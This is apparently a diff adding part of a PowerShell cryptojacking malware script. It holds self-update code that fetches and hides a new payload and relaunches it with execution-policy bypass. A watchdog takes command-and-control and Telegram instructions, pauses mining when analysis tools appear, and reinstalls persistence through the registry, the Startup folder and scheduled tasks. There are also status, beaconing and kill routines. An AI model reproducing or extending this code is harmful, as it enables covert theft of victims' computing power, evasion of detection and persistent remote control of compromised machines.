+    Invoke-WebRequest -Uri $u -OutFile $tmp -UseBasicParsing -TimeoutSec 40 -Headers @{ 'User-Agent' = (_cfg 'ua' 'Mozilla/5.0') }
+    if (-not (Test-Path $tmp)) { return }
+    $new = [IO.File]::ReadAllText($tmp)
+    if ($new.Length -lt 500) { Remove-Item $tmp -Force; return }
+    $nh = (Get-FileHash -Path $tmp -Algorithm SHA256).Hash
+    $ch = ''
+    if (Test-Path $Stable) { try { $ch = (Get-FileHash -Path $Stable -Algorithm SHA256).Hash } catch {} }
+    if ($nh -eq $ch) { Remove-Item $tmp -Force; return }
+
+    Log ('self-update: new payload ' + $nh.Substring(0,8))
+    # write NEXT generation beside the running file (running script is locked)
+    $next = Join-Path $Root ($AppName + '_n.ps1')
+    Copy-Item $tmp $next -Force
+    Remove-Item $tmp -Force
+    try { (Get-Item $next).Attributes = 'Hidden,System' } catch {}
+
+    # hand off: launch next-gen watchdog from the new file, it will re-install itself
+    $ps = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
+    Start-Process -FilePath $ps -ArgumentList @('-w','hidden','-nop','-ep','bypass','-f', $next, '-Mode','watchdog') -WindowStyle Hidden | Out-Null
+    Log 'self-update: handed off to next generation'
+    Beacon (Format-Beacon 'updated' (Get-Hashrate))
+    Start-Sleep -Seconds 3
+    exit
+  } catch { Log ('self-update err: ' + $_.Exception.Message) }
+}
+
+function Invoke-Watchdog {
+  try {
+    $m = New-Object System.Threading.Mutex($false, ('Global\' + $AppName + '_wd'))
+    if (-not $m.WaitOne(0)) { return }
+  } catch {}
+  Log 'watchdog online'
+  $tick = [int](_cfg 'tick' 20)
+  $n = 0
+  $stall = 0
+  $stallMax = [int](_cfg 'stallRestarts' 3)
+  while ($true) {
+    Invoke-TelegramControl
+    if (-not (Check-C2)) { Stop-Miner; Remove-Persistence; Log 'killed by c2'; break }
+    $gate = Get-Gate
+    $p = Get-MiningProcess
+    if (Test-AnalysisTools) { if ($p) { Stop-Miner } }
+    elseif ($gate) { if ($p) { Suspend-Miner | Out-Null }; Log ('pause: ' + $gate) }
+    else {
+      if (-not $p) { Start-Miner | Out-Null; $stall = 0 }
+      else {
+        Resume-Miner | Out-Null
+        # stall recovery: GPU driver resets (Optimus/hybrid) leave the miner alive but idle
+        if ($n -gt 6) {
+          $hr = Get-Hashrate
+          if ($hr -le 0) {
+            $stall++
+            Log ('hashrate 0 -> stall ' + $stall + '/' + $stallMax)
+            if ($stall -ge $stallMax) { Stop-Miner; Start-Sleep -Seconds 3; Start-Miner | Out-Null; $stall = 0; Log 'miner recycled after stall' }
+          } else { $stall = 0 }
+        }
+      }
+    }
+    $n++
+    if (($n % [int](_cfg 'beaconEvery' 30)) -eq 0) {
+      Beacon (Format-Beacon 'stats' (Get-Hashrate))
+      if (-not (Test-Path $CfgFile)) { Write-MinerConfig }
+      if (-not (Get-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name $AppName -ErrorAction SilentlyContinue)) { Install-Persistence | Out-Null }
+      if (($n % ([int](_cfg 'updateEvery' 30) * [int](_cfg 'beaconEvery' 30))) -eq 0) { Invoke-SelfUpdate }
+    }
+    Start-Sleep -Seconds $tick
+  }
+}
+
+function Invoke-Status {
+  $p = Get-MiningProcess
+  $persist = @()
+  try { if (Get-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name $AppName -ErrorAction Stop) { $persist += 'registry' } } catch {}
+  try { if (Test-Path (Join-Path ([Environment]::GetFolderPath('Startup')) ($AppName + '.cmd'))) { $persist += 'startup' } } catch {}
+  try { & schtasks.exe /Query /TN $AppName /FO LIST 2>$null | Out-Null; if ($LASTEXITCODE -eq 0) { $persist += 'schtask' } } catch {}
+  $g = Get-Gate
+  Write-Host ''
+  Write-Host '================ CRYPTOJACK STATUS ================'
+  Write-Host (' app        : ' + $AppName)
+  Write-Host (' root       : ' + $Root)
+  Write-Host (' miner      : staged=' + (Test-Path $MinerExe))
+  Write-Host (' running    : ' + [bool]$p + $(if ($p) { ' pid=' + $p.Id } else { '' }))
+  Write-Host (' hashrate   : ' + (Get-Hashrate) + ' H/s')
+  Write-Host (' paused     : ' + (Test-Path $PauseMark))
+  Write-Host (' gate       : ' + $(if ($g) { $g } else { 'clear' }))
+  Write-Host (' idle       : ' + (Get-Idle) + 's')
+  $gi = Get-GpuInfo
+  Write-Host (' temp       : ' + (Get-Temp) + 'C')
+  Write-Host (' gpu        : ' + $(if ($gi.count -gt 0) { $gi.name + ' [' + $(if($gi.nvidia){'nvidia '}) + $(if($gi.amd){'amd '}) + $(if($gi.intel){'intel'}) + ']' } else { 'none' }))
+  Write-Host (' gpu mode   : ' + (_cfg 'gpuMode' 'auto') + '  cuda-plugin=' + (Test-Path (Join-Path $Root 'xmrig-cuda.dll')))
+  Write-Host (' persistence: ' + $(if ($persist.Count) { $persist -join ',' } else { 'none' }))
+  Write-Host (' pool       : ' + $POOL)
+  Write-Host (' wallet     : ' + $WALLET.Substring(0, [Math]::Min(14, $WALLET.Length)) + '...')
+  Write-Host '---------------- last log -------------------------'
+  if (Test-Path $LogFile) { Get-Content $LogFile -Tail 12 | ForEach-Object { Write-Host (' ' + $_) } }
+  Write-Host '=================================================='
+  Write-Host ''
+}
+
+function Invoke-Kill {
+  Log 'KILL MODE'
+  Stop-Miner
+  Remove-Persistence
+  try {
+    Get-CimInstance -ClassName Win32_Process -Filter "Name='powershell.exe'" -ErrorAction Stop |
+      Where-Object { $_.CommandLine -match 'watchdog' -and $_.CommandLine -match [regex]::Escape($AppName) } |
+      ForEach-Object { Stop-Process -Id $_.ProcessId -Force }
+  } catch {}
+  Start-Sleep -Seconds 1
+  if (-not [bool](_cfg 'keepFiles' $false)) {
+    try { Remove-Item (Join-Path $Root '*') -Recurse -Force -Exclude 'svc.log' } catch {}
+  }
+  Beacon (Format-Beacon 'killed' 0)
+  Log 'clean'
+}
+
+switch ($Mode) {
+  'test'     { Invoke-Test }
+  'install'  { Invoke-Install }
+  'watchdog' { Invoke-Watchdog }
+  'mine'     { Ensure-Miner | Out-Null; Write-MinerConfig; Start-Miner | Out-Null }
+  'status'   { Invoke-Status }
+  'kill'     { Invoke-Kill }
+}
